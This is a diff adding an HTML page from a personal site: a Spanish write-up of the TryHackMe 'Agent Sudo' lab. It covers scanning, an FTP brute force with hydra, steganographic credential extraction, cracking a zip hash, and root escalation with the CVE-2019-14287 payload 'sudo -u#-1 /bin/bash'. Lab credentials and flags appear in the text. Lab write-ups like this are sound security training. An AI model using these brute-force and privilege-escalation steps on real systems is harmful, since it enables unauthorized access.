@@ -1,0 +1,395 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Agent Sudo - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Agent Sudo - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Agent Sudo - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      11/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Linux
+        </span>
+      
+        <span class="badge bg-secondary">
+          FTP
+        </span>
+      
+        <span class="badge bg-secondary">
+          Bruteforce
+        </span>
+      
+        <span class="badge bg-secondary">
+          Steganography
+        </span>
+      
+        <span class="badge bg-secondary">
+          SSH
+        </span>
+      
+        <span class="badge bg-secondary">
+          Sudo
+        </span>
+      
+        <span class="badge bg-secondary">
+          CVE-2019-14287
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-agentSudo/agentSudo_logo.png" alt="Logo Máquina Agent Sudo" /></p>
+
+<p>Para resolver Agent Sudo realizamos un reconocimiento inicial identificando servicios FTP, SSH y HTTP. Durante la enumeración web se descubrió un comportamiento en la cabecera <code class="language-plaintext highlighter-rouge">User-Agent</code> que permitió obtener un usuario válido. Posteriormente, mediante fuerza bruta sobre FTP se obtuvieron credenciales y, a través de técnicas de esteganografía y decodificación, se accedió al sistema por SSH. Finalmente, se escalaron privilegios explotando una vulnerabilidad en <code class="language-plaintext highlighter-rouge">sudo</code> (<strong><em>CVE-2019-14287</em></strong>) para obtener acceso como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos; el puerto 21 <strong><em>FTP</em></strong>, el puerto 22 <strong><em>SSH</em></strong> y el puerto 80 servidor <strong><em>Apache</em></strong>.</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos y que se está ejecutando en ellos, vamos a indagar más.</p>
+
+<p>Primero, el puerto 21 FTP es un protocolo que permite la transferencia de archivos entre un cliente y un servidor, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Después, el puerto 22 SSH es un protocolo que nos permite entablar una conexión remota con la máquina víctima proporcionándonos una shell, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Por último, el puerto 80 HTTP está sirviendo un servidor Apache. Si accedemos mediante el navegador a dicho servicio, podemos ver una página simple con solo texto.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/accesoServidorApache.png" alt="Acceso servidor Apache" /></p>
+
+<p>En dicha página nos dice si utilizamos nuestro propio <strong><em>codename</em></strong> en el <code class="language-plaintext highlighter-rouge">User-Agent</code>, podremos acceder al sitio. Para ello, vamos a intentar con la herramienta <code class="language-plaintext highlighter-rouge">curl</code> diferentes <code class="language-plaintext highlighter-rouge">User-Agent</code>. Al probar primero un caracter, damos que la letra <code class="language-plaintext highlighter-rouge">C</code> nos redirije hacia el archivo <code class="language-plaintext highlighter-rouge">agent_C_attention.php</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-A</span> <span class="s2">"C"</span> http://&lt;IP victima&gt;/ <span class="nt">-i</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/curlUserAgent.png" alt="Curl User Agent" /></p>
+
+<p>Nos muestra un posible usuario <code class="language-plaintext highlighter-rouge">chris</code> y nos dice que su contraseña es débil.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/agent_C_attention.php
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/usuarioApache.png" alt="Usuario Apache" /></p>
+
+<p>Para descubrir más sobre el sitio web, vamos a hacer descubrimientos de directorios/archivos en el servidor. Para ello, utilizaremos la herramienta Gobuster que nos reportará que directorios válidos podemos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/ <span class="nt">-x</span> txt,php,html <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/gobusterApache.png" alt="Gobuster servidor Apache" /></p>
+
+<p>Nos ha reportado solo el archivo <code class="language-plaintext highlighter-rouge">index.php</code>, es decir, no existe ningún directorio o archivo más en el servidor Apache.</p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Teniendo todos los datos que hemos enumerado en la fase anterior, vamos a intentar acceder por el servicio FTP. Utilizamos la herramienta Hydra para realizar un ataque por diccionario con el usuario que hemos recogido y las contraseñas comunes almacenadas en el diccionario llamado <code class="language-plaintext highlighter-rouge">rockyou.txt</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>hydra <span class="nt">-l</span> chris <span class="nt">-P</span> /usr/share/wordlists/rockyou.txt ftp://&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/hydraCredenciales.png" alt="Hydra Credenciales" /></p>
+
+<p>Nos reportó unas credenciales válidad para acceder al servicio FTP: <code class="language-plaintext highlighter-rouge">chris:crystal</code>. Si accedemos, podemos ver unos archivos llamados: <code class="language-plaintext highlighter-rouge">To_agentJ.txt</code>, <code class="language-plaintext highlighter-rouge">cute-alien.jpg</code> y <code class="language-plaintext highlighter-rouge">cutie.png</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ftp chris@&lt;IP victima&gt;
+
+<span class="nb">dir
+
+</span>get To_agentJ.txt
+
+get cute-alien.jpg
+
+get cutie.png
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/archivosFTP.png" alt="Archivos FTP" /></p>
+
+<p>Si miramos el archivo <code class="language-plaintext highlighter-rouge">To_agentJ.txt</code>, podemos ver que nos dice que la contraseña se almacena en las imagenes falsas. Esto se puede tratar de técnica de <strong><em>Esteganografía</em></strong>, ocultar información dentro de imágenes.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>To_agentJ.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/archivoToAgent.png" alt="Archivo To_agent" /></p>
+
+<p>Ahora, utilizamos la herramienta <code class="language-plaintext highlighter-rouge">binwalk</code> para extraer dicha información.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo </span>binwalk <span class="nt">-e</span> cutie.png <span class="nt">--run-as</span><span class="o">=</span>root
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/binwalkCutie.png" alt="Binwalk Cutie" /></p>
+
+<p>Al intentar con la imagen <code class="language-plaintext highlighter-rouge">cutie.png</code>, nos a extraido varios archivos, uno de ellos es un comprimido llamado <code class="language-plaintext highlighter-rouge">8702.zip</code>.</p>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/binwalkArchivos.png" alt="Binwalk Archivos" /></p>
+
+<p>Este comprimido está protegido por contraseña. Para ello, obtenemos el hash para más tarde crackearlo.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>zip2john 8702.zip <span class="o">&gt;</span> <span class="nb">hash</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/obtenerHash.png" alt="Obtener Hash" /></p>
+
+<p>Ahora. vamos a crackear dicho hash con la herramienta <code class="language-plaintext highlighter-rouge">john</code>. Al ejecutarlo, podemos ver que nos ha reporta una contraseña (<code class="language-plaintext highlighter-rouge">alien</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>john <span class="nb">hash</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/crakearHash.png" alt="Crackear Hash" /></p>
+
+<p>Ahora que hemos obtenido la contraseña, vamos a descomprimir y a obtener dichos archivos.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>7z x 8702.zip <span class="nt">-p</span><span class="s2">"alien"</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/descomprimirZIP.png" alt="Descomprimir ZIP" /></p>
+
+<p>Nos ha dado un archivo llamado <code class="language-plaintext highlighter-rouge">To_agentR.txt</code>. En su contenido podemos ver que nos proporciona una contraseña (<code class="language-plaintext highlighter-rouge">QXJlYTUx</code>) para dichas imagenes.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>To_agentR.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/contenidoToAgentR.png" alt="Contenido ToAgentR" /></p>
+
+<p>Vemos que dicha contraseña está en <code class="language-plaintext highlighter-rouge">base64</code>, y si la desciframos nos dá la contraseña <code class="language-plaintext highlighter-rouge">Area51</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">echo</span> <span class="s2">"QXJlYTUx"</span> | <span class="nb">base64</span> <span class="nt">-d</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/base64Password.png" alt="Base64 Password" /></p>
+
+<p>Ahora, vamos a obtener los archivos de dichas imagenes, proporcionando la contraseña <code class="language-plaintext highlighter-rouge">Area51</code>. La unica imagen que tiene información es <code class="language-plaintext highlighter-rouge">cute-alien.jpg</code>, tiene un archivo llamado <code class="language-plaintext highlighter-rouge">message.txt</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>steghide extract <span class="nt">-sf</span> cute-alien.jpg
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/archivoImagen.png" alt="Archivo Imagen" /></p>
+
+<p>El archivo <code class="language-plaintext highlighter-rouge">message.txt</code> contiene una contraseña (<code class="language-plaintext highlighter-rouge">hackerrules!</code>) que podemos utilizar y vá dirijida al usuario <code class="language-plaintext highlighter-rouge">james</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>message.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/archivoMessage.png" alt="Archivo Message" /></p>
+
+<p>Vamos a probar dichas credenciales que tenemos en el servicio SSH (<code class="language-plaintext highlighter-rouge">james:hackerrules!</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh james@&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/accesoSSH.png" alt="Acceso SSH" /></p>
+
+<p>Por último, podemos obtener la flag del usuario (<code class="language-plaintext highlighter-rouge">b03d975e8c92a7c04146cfa7a5a313c7</code>) del archivo <code class="language-plaintext highlighter-rouge">user_flag.txt</code> en su directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>user_flag.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/flagUser.png" alt="Flag User" /></p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso a la máquina víctima, solo debemos de elevar privilegios hacia el usuario <code class="language-plaintext highlighter-rouge">root</code>. Analizando un poco más la máquina, podemos ver que tenemos permisos de <code class="language-plaintext highlighter-rouge">sudo</code> para ejecutar <code class="language-plaintext highlighter-rouge">bash</code> con todos los usuarios menos con <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> <span class="nt">-l</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/sudoPermisos.png" alt="Sudo Permisos" /></p>
+
+<p>Luego, vamos a obtener la versión de <code class="language-plaintext highlighter-rouge">sudo</code> para ver si tiene alguna vulnerabilidad. Dicha versión es la <code class="language-plaintext highlighter-rouge">1.8.21p2</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> <span class="nt">-V</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/sudoVersion.png" alt="Sudo Versión" /></p>
+
+<p>Investigando, podemos ver que dicha versión es vulnerable por el <code class="language-plaintext highlighter-rouge">CVE-2019-14287</code>.</p>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/sudoCVE.png" alt="Sudo CVE" /></p>
+
+<p>Para obtener una shell de <code class="language-plaintext highlighter-rouge">root</code> mediante dicha vulnerabilidad, solo debemos de ejecutar dicho payload y nos proporcionará dicha shell.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> <span class="nt">-u</span><span class="c">#-1 /bin/bash</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/shellRoot.png" alt="Shell Root" /></p>
+
+<p>Por último, podemos obtener la flag de root (<code class="language-plaintext highlighter-rouge">b53a02f55b57d4439e3341834d70c062</code>) del archivo <code class="language-plaintext highlighter-rouge">root.txt</code> en su directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /root/root.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-agentSudo/flagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se identificaron varios servicios expuestos, destacando FTP, SSH y un servidor web. Durante la enumeración se descubrió un comportamiento en la cabecera <code class="language-plaintext highlighter-rouge">User-Agent</code> que permitió obtener un usuario válido, el cual fue utilizado en un ataque de fuerza bruta sobre FTP para obtener credenciales.</p>
+
+<p>Tras acceder al sistema, se utilizaron técnicas de esteganografía y decodificación para obtener nuevas credenciales y acceder mediante SSH. Finalmente, se identificó una vulnerabilidad en <code class="language-plaintext highlighter-rouge">sudo</code> que permitió escalar privilegios a <code class="language-plaintext highlighter-rouge">root</code>, logrando el control total de la máquina.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
